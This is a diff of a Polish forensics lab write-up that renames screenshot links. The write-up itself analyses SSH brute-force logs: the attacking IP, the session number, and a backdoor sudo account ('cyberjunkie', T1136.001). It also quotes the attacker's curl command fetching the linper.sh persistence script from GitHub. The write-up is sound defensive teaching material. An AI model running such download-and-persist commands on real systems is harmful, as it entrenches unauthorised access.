@@ -2,21 +2,21 @@
 
 1. Archiwum jest typu zip, ale użyto nowoczesnego szyfrowania AES (Advanced Encryption Standard) zamiast starszego ZipCrypto, przez co polecenie `unzip` nie jest w stanie poprawnie rozpakować archiwum (błąd 99)
 
-   ![780](Images/Pasted%20image%2020261202104317.png)
+   ![780](Images/image_1.png)
 
 2. Należy zastosować nowszy standard 7zip, który obsługuje obecne algorytmy szyfrujące oraz pozwala na większą kompresję danych w porównaniu do zip. 7zip potrafi również rozpakowywać archiwa zip. Opcja `x` zachowuje strukturę katalogów z archiwum.
 
-   ![720](Images/Pasted%20image%2020261202103154.png)
+   ![720](Images/image_2.png)
 
 3. Odczytujemy zawartość pliku binarnego `wtmp` za pomocą skryptu z zadania. `TZ=UTC` ustawia czas wyświetlany przez skrypt na UTC (ważne żeby zachować prawidłową linię czasu). `column -t -s $'\t'` poprawia nam formatowanie kolumn tak, aby plik był bardziej czytelny.
 
-   ![1050](Images/Pasted%20image%2020261202105341.png)
+   ![1050](Images/image_3.png)
 
 ## 2. Właściwe ćwiczenie ~ udany atak typu *Brute Force*, utworzenie użytkownika, pobranie skryptu z Internetu
 
 1. W pliku `auth.log` widzimy historię połączeń z zakresu od `Mar  6 06:18:01` do `Mar  6 06:41:01`. Jeśli wiemy, że przeprowadzono atak typu *Brute Force* powinniśmy szukać wielu nieudanych prób logowania pochodzących z jednego hosta w krótkim okresie czasu:
 
-   ![1050](Images/Pasted%20image%2020261202110842.png)
+   ![1050](Images/image_4.png)
 
    Na screenie widać wiele prób logowania w ciągu jednej sekundy o godz. 6:31 z hosta o adresie IP `65.2.151.68`.
 
@@ -24,23 +24,23 @@
 
    **Screen z logów uwierzytelniania:**
 
-   ![1000](Images/Pasted%20image%2020261202111511.png)
+   ![1000](Images/image_5.png)
 
    **Screen z logów sesji:**
 
-   ![1200](Images/Pasted%20image%2020261202112333.png)
+   ![1200](Images/image_6.png)
 
-   ![1200](Images/Pasted%20image%2020261202112219.png)
+   ![1200](Images/image_7.png)
 
 3. Sesje logowania przez SSH są monitorowane. Po zalogowaniu się przypisywany jest im numer sesji. W tym przypadku numer sesji to `34` co widać na screenie z logów uwierzytelniania.
 
 4. Atakujący dodał nową grupę oraz nowego użytkownika (z hasłem) z wysokimi uprawnieniami jako metoda persystancji - utrzymania się w systemie (był zalogowany jako `root`, więc mógł to zrobić)
 
-   ![1100](Images/Pasted%20image%2020261202113025.png)
+   ![1100](Images/image_8.png)
 
    **Dodanie do grupy `sudo`(najwyższe uprawnienia w systemie)**
 
-   ![920](Images/Pasted%20image%2020261202113051.png)
+   ![920](Images/image_9.png)
 
    Jest to metoda persystancji sklasyfikowana jako `T1136.001` przez *MITRE ATT&CK*. `T1136` odpowiada za utworzenie konta, `.001` oznacza użytkownika lokalnego.
 
@@ -48,19 +48,19 @@
 
    **Wylogowanie z konta `root`:**
 
-   ![1000](Images/Pasted%20image%2020261202114943.png)
+   ![1000](Images/image_10.png)
 
    **Zalogowanie na nowe konto `cyberjunkie`:**
 
-   ![1000](Images/Pasted%20image%2020261202115037.png)
+   ![1000](Images/image_11.png)
 
    **Screen z logów sesji:**
 
-   ![1200](Images/Pasted%20image%2020261202115607.png)
+   ![1200](Images/image_12.png)
 
 6. Atakujący wykorzystuje nowe konto (z wysokimi uprawnieniami), aby pobrać z Internetu skrypt za pomocą komendy `curl`
 
-   ![1200](Images/Pasted%20image%2020261202115840.png)
+   ![1200](Images/image_13.png)
 
    **Komenda (ze screena):** `COMMAND=/usr/bin/curl https://raw.githubusercontent.com/montysecurity/linper/main/linper.sh`
 
